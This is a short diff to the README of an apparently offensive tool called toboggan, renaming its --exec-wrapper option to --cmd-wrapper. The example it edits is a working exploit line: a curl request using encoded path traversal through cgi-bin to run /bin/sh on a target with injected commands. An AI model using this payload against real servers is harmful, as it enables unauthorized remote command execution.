@@ -158,14 +158,14 @@ toboggan --request burp_request.xml
 Wrap any shell command that contains a command injection point using the `||cmd||` placeholder:
 
 ```shell
-toboggan --exec-wrapper 'curl -s --path-as-is -d "echo Content-Type: text/plain; echo; ||cmd||" "http://192.168.216.188/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh"'
+toboggan --cmd-wrapper 'curl -s --path-as-is -d "echo Content-Type: text/plain; echo; ||cmd||" "http://192.168.216.188/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh"'
 ```
 
 ## Usage
 
 ```shell
 toboggan <module> [options]
-toboggan --exec-wrapper '<command_template>'
+toboggan --cmd-wrapper '<command_template>'
 toboggan --request <burp_file>
 ```
 
